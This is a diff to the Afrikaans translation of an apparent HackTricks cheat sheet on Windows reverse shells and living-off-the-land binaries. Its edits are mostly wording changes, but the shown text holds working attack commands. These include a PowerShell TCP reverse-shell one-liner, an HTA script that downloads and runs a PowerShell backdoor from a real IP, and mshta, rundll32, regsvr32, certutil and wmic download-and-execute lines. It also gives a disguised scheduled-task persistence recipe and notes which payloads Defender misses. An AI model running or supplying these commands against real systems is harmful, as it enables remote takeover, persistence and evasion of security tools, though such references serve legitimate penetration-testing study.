@@ -5,9 +5,9 @@
 ## Lolbas
 
 Die bladsy [lolbas-project.github.io](https://lolbas-project.github.io/) is vir Windows, net soos [https://gtfobins.github.io/](https://gtfobins.github.io/) vir Linux is.<sup>[[13]](#references)[[14]](#references)</sup>
-Windows gebruik access tokens en privileges vir proses-sekuriteit, en Windows 11 sluit ook ’n opsionele `sudo`-opdrag in.<sup>[[11]](#references)[[12]](#references)</sup> Dit is nuttig om te weet **hoe** sommige **binaries** misbruik kan word om onverwagte aksies uit te voer, soos om **arbitrêre kode uit te voer**.<sup>[[13]](#references)</sup>
+Windows gebruik toegangstokens en voorregte vir prosessekuriteit, en Windows 11 sluit ook ’n opsionele `sudo`-opdrag in.<sup>[[11]](#references)[[12]](#references)</sup> Dit is nuttig om te weet **hoe** sommige **binêre programme** (mis)bruik kan word om onverwagte aksies uit te voer, soos om **willekeurige kode uit te voer**.<sup>[[13]](#references)</sup>
 
-Die basiese Windows reverse-shell-payloads wat hieronder versamel is, word ook in die HighOn.Coffee- en PayloadsAllTheThings-cheat sheets gedokumenteer; pas paaie en geïnstalleerde interpreteerders vir die teiken aan.<sup>[[1]](#references)[[4]](#references)</sup>
+Die basiese Windows-reverse-shell-payloads wat hieronder versamel is, word ook in die HighOn.Coffee- en PayloadsAllTheThings-naslaanblaaie gedokumenteer; pas die paaie en geïnstalleerde interpreteerders vir die teiken aan.<sup>[[1]](#references)[[4]](#references)</sup>
 
 ## NC
 
@@ -35,7 +35,7 @@ ncat -l <PORT eg.443> --ssl
 
 ## SBD
 
-**[sbd](https://www.kali.org/tools/sbd/) is ’n draagbare en veilige Netcat-alternatief**. Dit werk op Unix-agtige stelsels en Win32. Met kenmerke soos sterk enkripsie, programuitvoering, aanpasbare bronpoorte en voortdurende herkoppeling bied sbd ’n veelsydige oplossing vir TCP/IP-kommunikasie. Windows-gebruikers kan die sbd.exe-weergawe van die Kali Linux-verspreiding as ’n betroubare plaasvervanger vir Netcat gebruik.<sup>[[15]](#references)</sup>
+**[sbd](https://www.kali.org/tools/sbd/) is 'n draagbare en veilige alternatief vir Netcat**. Dit werk op Unix-agtige stelsels en Win32. Met kenmerke soos sterk enkripsie, programuitvoering, aanpasbare bronpoorte en voortdurende herverbinding bied sbd 'n veelsydige oplossing vir TCP/IP-kommunikasie. Vir Windows-gebruikers kan die sbd.exe-weergawe uit die Kali Linux-verspreiding as 'n betroubare plaasvervanger vir Netcat gebruik word.<sup>[[15]](#references)</sup>
 
 ```bash
 # Victims machine
@@ -105,15 +105,15 @@ Start-Process -NoNewWindow powershell "IEX(New-Object Net.WebClient).downloadStr
 echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.13:8000/PowerUp.ps1') | powershell -noprofile
 ```
 
-Proses wat ’n netwerkoproep maak: **powershell.exe**\
-Payload op skyf geskryf: **NEE** (_ten minste nêrens waar ek dit met procmon kon vind nie !_).<sup>[[5]](#references)</sup>
+Proses wat ’n netwerkoproep uitvoer: **powershell.exe**\
+Loonvrag op skyf geskryf: **NEE** (_ten minste nêrens waar ek dit met procmon kon vind nie!_).<sup>[[5]](#references)</sup>
 
 ```bash
 powershell -exec bypass -f \\webdavserver\folder\payload.ps1
 ```
 
 Proses wat die netwerkoproep uitvoer: **svchost.exe**\
-Payload wat op skyf geskryf is: **WebDAV client local cache**.<sup>[[5]](#references)</sup>
+Loonvrag wat op skyf geskryf is: **WebDAV-kliënt se plaaslike kas**.<sup>[[5]](#references)</sup>
 
 **Eenreël-opdrag:**
 
@@ -121,11 +121,11 @@ Payload wat op skyf geskryf is: **WebDAV client local cache**.<sup>[[5]](#refere
 $client = New-Object System.Net.Sockets.TCPClient("10.10.10.10",80);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2  = $sendback + "PS " + (pwd).Path + "> ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
 ```
 
-**Kry meer inligting oor verskillende Powershell Shells aan die einde van hierdie dokument**
+**Kry meer inligting oor verskillende Powershell-shells aan die einde van hierdie dokument**
 
 ## Mshta
 
-- [Van hier af](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [Van hier](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
 ```bash
 mshta vbscript:Close(Execute("GetObject(""script:http://webserver/payload.sct"")"))
@@ -139,17 +139,17 @@ mshta http://webserver/payload.hta
 mshta \\webdavserver\folder\payload.hta
 ```
 
-#### **Voorbeeld van hta-psh reverse shell (gebruik hta om PS backdoor af te laai en uit te voer)**
+#### <span class="translation-source-anchor" id="example-of-hta-psh-reverse-shell-use-hta-to-download-and-execute-ps-backdoor"></span>**Voorbeeld van ’n hta-psh-reverse shell (gebruik hta om ’n PS-agterdeur af te laai en uit te voer)**
 
 ```xml
  <scRipt language="VBscRipT">CreateObject("WscrIpt.SheLL").Run "powershell -ep bypass -w hidden IEX (New-ObjEct System.Net.Webclient).DownloadString('http://119.91.129.12:8080/1.ps1')"</scRipt>
 ```
 
-**Jy kan baie maklik ’n Koadic-zombie aflaai en uitvoer deur die hta-stager te gebruik**.<sup>[[3]](#references)</sup>
+**Jy kan baie maklik ’n Koadic-zombie aflaai en uitvoer met die stager hta**.<sup>[[3]](#references)</sup>
 
-#### hta-voorbeeld
+#### <span class="translation-source-anchor" id="hta-example"></span>hta-voorbeeld
 
-[**Van hier af**](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f).<sup>[[7]](#references)</sup>
+[**Van hier**](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f).<sup>[[7]](#references)</sup>
 
 ```xml
 <html>
@@ -168,7 +168,7 @@ mshta \\webdavserver\folder\payload.hta
 
 #### **mshta - sct**
 
-[**Van hier af**](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17).<sup>[[8]](#references)</sup>
+[**Van hier**](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17).<sup>[[8]](#references)</sup>
 
 ```xml
 <?XML version="1.0"?>
@@ -199,11 +199,11 @@ msf exploit(windows/misc/hta_server) > exploit
 Victim> mshta.exe //192.168.1.109:8080/5EEiDSd70ET0k.hta #The file name is given in the output of metasploit
 ```
 
-**Deur Defender bespeur**
+**Deur die verdediger opgespoor**
 
 ## **Rundll32**
 
-[**DLL-hello-wêreld-voorbeeld**](https://github.com/carterjones/hello-world-dll)
+[**Dll-voorbeeld van hello world**](https://github.com/carterjones/hello-world-dll)
 
 - [Van hier af](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
@@ -215,11 +215,11 @@ rundll32 \\webdavserver\folder\payload.dll,entrypoint
 rundll32.exe javascript:"\..\mshtml,RunHTMLApplication";o=GetObject("script:http://webserver/payload.sct");window.close();
 ```
 
-**Bespeur deur Defender**
+**Deur die verdediger opgespoor**
 
 **Rundll32 - sct**
 
-Herbruik die scriptlet wat in die [mshta - sct](#mshta-sct)-afdeling gewys word; die voorste kommentaar bevat die ooreenstemmende `rundll32.exe`-lanseerder.<sup>[[8]](#references)</sup>
+Hergebruik die scriptlet wat in die [mshta - sct](#mshta-sct)-afdeling getoon word; die kommentaar aan die begin daarvan bevat die ooreenstemmende `rundll32.exe`-lanseerder.<sup>[[8]](#references)</sup>
 
 #### **Rundll32 - Metasploit**
 
@@ -252,14 +252,14 @@ regsvr32 /u /n /s /i:http://webserver/payload.sct scrobj.dll
 regsvr32 /u /n /s /i:\\webdavserver\folder\payload.sct scrobj.dll
 ```
 
-**Deur defender opgespoor**
+**Deur die verdediger opgespoor**
 
-#### Regsvr32 – arbitrêre DLL-uitvoer met /i-argument (toegangsbeheer en volharding)
+#### <span class="translation-source-anchor" id="regsvr32--arbitrary-dll-export-with-i-argument-gatekeeping--persistence"></span>Regsvr32 – willekeurige DLL-uitvoerfunksie met /i-argument (toegangsbeheer en persistensie)
 
-Benewens die laai van afgeleë scriptlets (`scrobj.dll`), laai `regsvr32.exe` ’n plaaslike DLL en roep sy `DllRegisterServer`-/`DllUnregisterServer`-exports aan. Pasgemaakte loaders misbruik dit dikwels om arbitrêre kode uit te voer terwyl hulle met ’n getekende LOLBin saamsmelt. Twee taktiese notas wat in die praktyk waargeneem is:<sup>[[6]](#references)</sup>
+Benewens die laai van afgeleë scriptlets (`scrobj.dll`), sal `regsvr32.exe` ’n plaaslike DLL laai en sy `DllRegisterServer`/`DllUnregisterServer`-uitvoerfunksies aanroep. Pasgemaakte laaiprogramme misbruik dit dikwels om willekeurige kode uit te voer terwyl hulle saamsmelt met ’n ondertekende LOLBin. Twee opmerkings oor werkwyses wat in die praktyk waargeneem is:<sup>[[6]](#references)</sup>
 
-- Toegangsbeheer-argument: Die DLL sluit af tensy ’n spesifieke skakelaar via `/i:<arg>` deurgegee word, bv. `/i:--type=renderer` om Chromium-rendererkinders na te boots. Dit verminder toevallige uitvoering en fnuik sandboxes.
-- Volharding: Skeduleer `regsvr32` om die DLL met stil uitvoering, hoë voorregte en die vereiste `/i`-argument uit te voer, terwyl dit as ’n opdateertaak vermom word:
+- Toegangsbeheerargument: die DLL sluit af tensy ’n spesifieke skakelaar via `/i:<arg>` deurgegee word, byvoorbeeld `/i:--type=renderer` om Chromium se renderer-kinderprosesse na te boots. Dit verminder onbedoelde uitvoering en bemoeilik ontleding in sandboxes.
+- Persistensie: skeduleer `regsvr32` om die DLL stilweg, met verhoogde voorregte en die vereiste `/i`-argument uit te voer, vermom as ’n opdateringstaak:
   ```powershell
   Register-ScheduledTask \
     -Action (New-ScheduledTaskAction -Execute "regsvr32" -Argument "/s /i:--type=renderer \"%APPDATA%\Microsoft\SystemCertificates\<name>.dll\"") \
@@ -270,7 +270,7 @@ Benewens die laai van afgeleë scriptlets (`scrobj.dll`), laai `regsvr32.exe` �
     -RunLevel Highest
   ```
 
-Sien ook: ClickFix clipboard‑na‑PowerShell-variant wat ’n JS-loader plaas en later volharding met `regsvr32` bewerkstellig.<sup>[[6]](#references)</sup>
+Sien ook: die ClickFix-knipbord-na-PowerShell-variant wat ’n JS-laaier voorberei en later met `regsvr32` volharding bewerkstellig.<sup>[[6]](#references)</sup>
 {{#ref}}
 ../../generic-methodologies-and-resources/phishing-methodology/clipboard-hijacking.md
 {{#endref}}
@@ -306,7 +306,7 @@ run
 #You will be given the command to run in the victim: regsvr32 /s /n /u /i:http://10.2.0.5:8080/82j8mC8JBblt.sct scrobj.dll
 ```
 
-**Jy kan baie maklik ’n Koadic-zombie aflaai en uitvoer met die regsvr-stager**.<sup>[[3]](#references)</sup>
+**Jy kan baie maklik ’n Koadic-zombie met die stager regsvr aflaai en uitvoer**.<sup>[[3]](#references)</sup>
 
 ## Certutil
 
@@ -324,7 +324,7 @@ Laai ’n B64exe af, dekodeer dit en voer dit uit.<sup>[[5]](#references)</sup>
 certutil -urlcache -split -f http://webserver/payload.b64 payload.b64 & certutil -decode payload.b64 payload.exe & payload.exe
 ```
 
-**Deur Defender opgespoor**
+**Deur die verdediger opgespoor**
 
 ## **Cscript/Wscript**
 
@@ -346,8 +346,8 @@ msfvenom -p cmd/windows/reverse_powershell lhost=10.2.0.5 lport=4444 -f vbs > sh
 \\webdavserver\folder\batchfile.bat
 ```
 
-Proses wat die netwerkoproep uitvoer: **svchost.exe**\
-Payload op skyf geskryf: **WebDAV client local cache**.<sup>[[5]](#references)</sup>
+Proses wat ’n netwerkoproep uitvoer: **svchost.exe**\
+Payload wat op skyf geskryf is: **WebDAV-kliënt se plaaslike kas**.<sup>[[5]](#references)</sup>
 
 ```bash
 msfvenom -p cmd/windows/reverse_powershell lhost=10.2.0.5 lport=4444 > shell.bat
@@ -358,7 +358,7 @@ impacket-smbserver -smb2support kali `pwd`
 \\10.8.0.3\kali\shell.bat
 ```
 
-**Deur Defender opgespoor**
+**Deur die verdediger opgespoor**
 
 ## **MSIExec**
 
@@ -375,17 +375,17 @@ Slagoffer:
 victim> msiexec /quiet /i \\10.2.0.5\kali\shell.msi
 ```
 
-**Bespeur**
+**Opgespoor**
 
 ## **Wmic**
 
-- [Van hier af](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [Van hier](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
 ```bash
 wmic os get /format:"https://webserver/payload.xsl"
 ```
 
-Voorbeeld van ’n xsl-lêer [hier](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7).<sup>[[10]](#references)</sup>
+Voorbeeld-xsl-lêer [van hier](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7).<sup>[[10]](#references)</sup>
 
 ```xml
 <?xml version='1.0'?>
@@ -401,7 +401,7 @@ Voorbeeld van ’n xsl-lêer [hier](https://gist.github.com/Arno0x/fa7eb036f6f45
 
 **Nie opgespoor nie**
 
-**Jy kan ’n Koadic zombie baie maklik aflaai en uitvoer met die stager wmic**.<sup>[[3]](#references)</sup>
+**Jy kan ’n Koadic-zombie baie maklik met die wmic-stager aflaai en uitvoer**.<sup>[[3]](#references)</sup>
 
 ## Msbuild
 
@@ -411,26 +411,26 @@ Voorbeeld van ’n xsl-lêer [hier](https://gist.github.com/Arno0x/fa7eb036f6f45
 cmd /V /c "set MB="C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe" & !MB! /noautoresponse /preprocess \\webdavserver\folder\payload.xml > payload.xml & !MB! payload.xml"
 ```
 
-Hierdie projek dokumenteer MSBuildShell as ’n PowerShell-gasheer wat toepassingwitlys en beperkings op `powershell.exe` kan omseil en ’n PowerShell-agtige shell kan verskaf.<sup>[[16]](#references)</sup>\
-Laai dit eenvoudig af en voer dit uit: [https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj](https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj).<sup>[[16]](#references)</sup>
+Hierdie projek dokumenteer MSBuildShell as 'n PowerShell-gasheer wat toepassingswitlysing en `powershell.exe`-beperkings kan omseil en 'n PowerShell-agtige shell kan bied.<sup>[[16]](#references)</sup>\
+Laai dit net af en voer dit uit: [https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj](https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj).<sup>[[16]](#references)</sup>
 
 ```
 C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe MSBuildShell.csproj
 ```
 
-**Nie opgespoor nie**
+**Nie bespeur nie**
 
-’n Kwaadwillige C#-projek kan ook ’n [MSBuild-ontwerptyddoelwit laat loop wanneer dit in Visual Studio oopgemaak word](../../windows-hardening/visual-studio-project-msbuild-execution.md), voordat enigiemand uitdruklik `MSBuild.exe` aanroep of die projek bou.<sup>[[28]](#references)</sup>
+’n Kwaadwillige C#-projek kan ook ’n [MSBuild-ontwerptyddoelwit uitvoer wanneer dit in Visual Studio oopgemaak word](../../desktop-application-security/visual-studio-project-msbuild-execution.md), voordat enigiemand uitdruklik `MSBuild.exe` aanroep of die projek bou.<sup>[[28]](#references)</sup>
 
 ## **CSC**
 
-Kompileer C#-kode op die slagoffer se masjien.<sup>[[17]](#references)[[18]](#references)</sup>
+Kompileer C#-kode op die slagoffer se rekenaar.<sup>[[17]](#references)[[18]](#references)</sup>
 
 ```
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /unsafe /out:shell.exe shell.cs
 ```
 
-Jy kan ’n basiese C#-reverse shell hier aflaai: [https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc](https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc)
+Jy kan 'n basiese C#-reverse shell van hier af aflaai: [https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc](https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc)
 
 **Nie opgespoor nie**
 
@@ -442,59 +442,59 @@ Jy kan ’n basiese C#-reverse shell hier aflaai: [https://gist.github.com/BankS
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\regasm.exe /u \\webdavserver\folder\payload.dll
 ```
 
-**Ek het dit nie probeer nie**
+**Ek het dit nog nie probeer nie**
 
 [**https://gist.github.com/Arno0x/71ea3afb412ec1a5490c657e58449182**](https://gist.github.com/Arno0x/71ea3afb412ec1a5490c657e58449182).<sup>[[2]](#references)</sup>
 
 ## Odbcconf
 
-- [Van hier af](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [Van hier](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
 ```bash
 odbcconf /s /a {regsvr \\webdavserver\folder\payload_dll.txt}
 ```
 
-**Ek het dit nie probeer nie**
+**Ek het dit nog nie probeer nie**
 
 [**https://gist.github.com/Arno0x/45043f0676a55baf484cbcd080bbf7c2**](https://gist.github.com/Arno0x/45043f0676a55baf484cbcd080bbf7c2).<sup>[[2]](#references)</sup>
 
-## Powershell Shells
+## Powershell-shells
 
 ### PS-Nishang
 
 [https://github.com/samratashok/nishang](https://github.com/samratashok/nishang)
 
-In die **Shells**-lêergids is daar baie verskillende shells. Om Invoke-_PowerShellTcp.ps1_ af te laai en uit te voer, maak ’n kopie van die script en voeg dit aan die einde van die lêer by:<sup>[[19]](#references)</sup>
+In die lêergids **Shells** is daar baie verskillende shells. Om Invoke-_PowerShellTcp.ps1_ af te laai en uit te voer, maak ’n kopie van die skrip en voeg die volgende aan die einde van die lêer by:<sup>[[19]](#references)</sup>
 
 ```
 Invoke-PowerShellTcp -Reverse -IPAddress 10.2.0.5 -Port 4444
 ```
 
-Begin om die script op ’n webbediener te bedien en voer dit aan die slagoffer se kant uit:<sup>[[19]](#references)[[20]](#references)[[21]](#references)</sup>
+Begin om die skrip op ’n webbediener aan te bied en voer dit aan die slagoffer se kant uit:<sup>[[19]](#references)[[20]](#references)[[21]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.11.0.134/shell2.ps1')|iex"
 ```
 
-Defender bespeur dit (nog) nie as kwaadwillige kode nie (3/04/2019).
+Defender bespeur dit nie as kwaadwillige kode nie (nog nie, 3/04/2019).
 
-**TODO: Gaan ander Nishang-shells na**
+**TODO: Gaan ander nishang-shells na**
 
 ### **PS-Powercat**
 
 [**https://github.com/besimorhino/powercat**](https://github.com/besimorhino/powercat)
 
-Laai dit af, begin ’n webbediener, begin die listener en voer dit aan die slagoffer se kant uit:<sup>[[22]](#references)</sup>
+Laai dit af, begin ’n webbediener, begin die luisteraar en voer dit aan die slagoffer se kant uit:<sup>[[22]](#references)</sup>
 
 ```
  powershell -exec bypass -c "iwr('http://10.2.0.5/powercat.ps1')|iex;powercat -c 10.2.0.5 -p 4444 -e cmd"
 ```
 
-Defender bespeur dit (nog) nie as kwaadwillige kode nie (3/04/2019).
+Defender bespeur dit (nog, op 3/04/2019) nie as kwaadwillige kode nie.
 
 **Ander opsies wat powercat bied:**
 
-Bind shells, Reverse shell (TCP, UDP, DNS), Port redirect, upload/download, Generate payloads, Serve files...<sup>[[22]](#references)</sup>
+Bind shells, reverse shells (TCP, UDP, DNS), poortherleiding, oplaai/aflaai, payloads genereer, lêers bedien...<sup>[[22]](#references)</sup>
 
 ```
 Serve a cmd Shell:
@@ -517,7 +517,7 @@ Start A Persistent Server That Serves a File:
 
 [https://github.com/EmpireProject/Empire](https://github.com/EmpireProject/Empire)
 
-Skep ’n PowerShell-lanseerder, stoor dit in ’n lêer en laai dit af en voer dit uit.<sup>[[23]](#references)[[26]](#references)[[27]](#references)</sup>
+Skep 'n powershell-lanseerder, stoor dit in 'n lêer, laai dit af en voer dit uit.<sup>[[23]](#references)[[26]](#references)[[27]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.2.0.5/launcher.ps1')|iex;powercat -c 10.2.0.5 -p 4444 -e cmd"
@@ -529,19 +529,19 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/launcher.ps1')|iex;powercat -c 
 
 [https://github.com/trustedsec/unicorn](https://github.com/trustedsec/unicorn)
 
-Skep ’n PowerShell-weergawe van die Metasploit-agterdeur met Unicorn.<sup>[[24]](#references)</sup>
+Skep ’n powershell-weergawe van ’n metasploit-agterdeur met unicorn.<sup>[[24]](#references)</sup>
 
 ```
 python unicorn.py windows/meterpreter/reverse_https 10.2.0.5 443
 ```
 
-Begin msfconsole met die geskepte resource:<sup>[[24]](#references)</sup>
+Begin msfconsole met die geskepte hulpbron:<sup>[[24]](#references)</sup>
 
 ```
 msfconsole -r unicorn.rc
 ```
 
-Begin ’n webbediener wat die _powershell_attack.txt_-lêer bedien en voer dit op die slagoffer uit:<sup>[[24]](#references)</sup>
+Begin 'n webbediener wat die _powershell_attack.txt_-lêer bedien en voer dit op die slagoffer uit:<sup>[[24]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
@@ -549,24 +549,24 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
 
 **As kwaadwillige kode opgespoor**
 
-## Meer
+## <span class="translation-source-anchor" id="more"></span>Meer
 
-[PS>Attack](https://github.com/jaredhaight/PSAttack) PS-konsole met ’n paar voorafgelaaide offensiewe PS-modules (geënkripteer)\
+[PS>Attack](https://github.com/jaredhaight/PSAttack) PS-konsole met sommige offensiewe PS-modules vooraf gelaai (geënkripteer)\
 [https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f9](https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f93c)[\
-[WinPWN](https://github.com/SecureThisShit/WinPwn) PS-konsole met ’n paar offensiewe PS-modules en proxy-opsporing (IEX).<sup>[[25]](#references)</sup>
+WinPWN](https://github.com/SecureThisShit/WinPwn) PS-konsole met sommige offensiewe PS-modules en proxy-opsporing (IEX).<sup>[[25]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>Verwysings
 
-- [1] [Reverse Shell-naslaanblad: PHP, ASP, Netcat, Bash en Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
+- [1] [Reverse-shell-kitsgids: PHP, ASP, Netcat, Bash en Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
 - [2] [Arno0x se GitHub Gists](https://gist.github.com/Arno0x)
-- [3] [Koadic – COM-opdrag- en beheerraamwerk](https://www.hackingarticles.in/koadic-com-command-control-framework/)
-- [4] [Reverse Shell-naslaanblad - PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
+- [3] [Koadic – COM-bevel-en-beheer-raamwerk](https://www.hackingarticles.in/koadic-com-command-control-framework/)
+- [4] [Reverse-shell-kitsgids - PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
 - [5] [Windows-eenreël-opdragte om ’n afgeleë payload af te laai en arbitrêre kode uit te voer](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)
-- [6] [Check Point Research – Onder die Pure-gordyn: Van RAT tot bouer tot kodeerder](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
-- [7] [calc.hta – HTA-voorbeeld van omgekeerde uitvoering (Arno0x gist)](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f)
-- [8] [scriptlet.sct – Voorbeeld van ’n mshta/rundll32-scriptlet (Arno0x gist)](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17)
-- [9] [regsvr32.sct – Voorbeeld van ’n Regsvr32-scriptlet (Arno0x gist)](https://gist.github.com/Arno0x/81a8b43ac386edb7b437fe1408b15da1)
-- [10] [wmic.xsl – Voorbeeld van ’n WMIC XSL-stylblad (Arno0x gist)](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7)
+- [6] [Check Point Research – Onder die suiwer gordyn: Van RAT tot bouer tot programmeerder](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
+- [7] [calc.hta – Voorbeeld van omgekeerde uitvoering met HTA (Arno0x-gist)](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f)
+- [8] [scriptlet.sct – Voorbeeld van ’n mshta/rundll32-scriptlet (Arno0x-gist)](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17)
+- [9] [regsvr32.sct – Voorbeeld van ’n Regsvr32-scriptlet (Arno0x-gist)](https://gist.github.com/Arno0x/81a8b43ac386edb7b437fe1408b15da1)
+- [10] [wmic.xsl – Voorbeeld van ’n WMIC XSL-stylblad (Arno0x-gist)](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7)
 - [11] [Toegangstokens – Win32-toepassings (Microsoft Learn)](https://learn.microsoft.com/en-us/windows/win32/secauthz/access-tokens)
 - [12] [Sudo vir Windows (Microsoft Learn)](https://learn.microsoft.com/en-us/windows/advanced-settings/sudo/)
 - [13] [LOLBAS](https://lolbas-project.github.io/)
@@ -574,16 +574,16 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
 - [15] [sbd | Kali Linux-nutsgoed](https://www.kali.org/tools/sbd/)
 - [16] [MSBuildShell](https://github.com/Cn33liz/MSBuildShell)
 - [17] [Samestelleropsies – reëls vir taalkenmerke (Microsoft Learn)](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/language)
-- [18] [Samestelleropsies – uitvoeropsies (Microsoft Learn)](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/output)
+- [18] [Samestelleropsies – afvoeropsies (Microsoft Learn)](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/output)
 - [19] [Nishang](https://github.com/samratashok/nishang)
 - [20] [Invoke-WebRequest (Microsoft Learn)](https://learn.microsoft.com/en-us/powershell/module/Microsoft.PowerShell.Utility/Invoke-WebRequest?view=powershell-5.1)
 - [21] [Invoke-Expression (Microsoft Learn)](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/invoke-expression?view=powershell-7.5)
 - [22] [powercat](https://github.com/besimorhino/powercat)
-- [23] [Empire (gear give repository)](https://github.com/EmpireProject/Empire)
+- [23] [Empire (geargiveerde bewaarplek)](https://github.com/EmpireProject/Empire)
 - [24] [Unicorn](https://github.com/trustedsec/unicorn)
 - [25] [WinPwn](https://github.com/SecureThisShit/WinPwn)
-- [26] [Empire-wiki](https://bc-security.gitbook.io/empire-wiki/)
-- [27] [multi_generate_agent | Empire-wiki](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
+- [26] [Empire Wiki](https://bc-security.gitbook.io/empire-wiki/)
+- [27] [multi_generate_agent | Empire Wiki](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
 - [28] [Unit 42 - Blinder Tunnel-veldtog teiken Irakse infrastruktuur](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
 
 {{#include ../../banners/hacktricks-training.md}}
